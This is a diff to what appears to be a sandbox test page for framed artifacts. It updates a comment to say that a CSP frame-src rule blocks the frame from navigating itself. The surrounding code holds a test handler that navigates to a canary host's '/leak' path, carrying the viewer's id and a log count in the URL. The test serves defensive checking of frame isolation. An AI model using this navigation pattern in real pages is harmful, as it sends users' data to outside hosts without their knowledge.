@@ -67,6 +67,6 @@ document.getElementById("topnav").onclick = () => {
   document.getElementById("topnav-result").textContent = r;
 };
 
-// residual risk: the frame navigates itself, carrying data in the URL (no CSP control exists for this)
+// self-navigation: shell CSP frame-src blocks navigating the frame to CANARY or APP
 document.getElementById("nav").onclick = () => { location.href = CANARY + "/leak?data=" + encodeURIComponent(JSON.stringify({ viewer: art.viewer.id, items: log.length })); };
 document.getElementById("navapp").onclick = () => { location.href = APP + "/api/me?from-artifact=1"; };
